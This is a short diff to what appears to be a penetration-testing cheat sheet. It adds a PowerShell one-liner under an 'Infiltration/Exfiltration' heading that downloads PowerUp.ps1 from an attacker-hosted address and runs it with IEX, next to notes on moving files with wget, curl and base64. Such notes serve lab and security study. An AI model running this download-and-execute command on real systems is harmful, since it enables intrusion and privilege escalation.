@@ -28,9 +28,11 @@ to verify it is behaving like an smtp server
 
 *thunderbird* - Mozzila email client
 
-## Exfiltration
+## Infiltration/Exfiltration
 ```
 wget
+Windows powershell version of wget ex:
+IEX(New-Object Net.WebClient).DownloadString('http://10.10.14.15:8000/PowerUp.ps1')
 curl
 base64 encode file, copy contents, then paste where needed
 ```
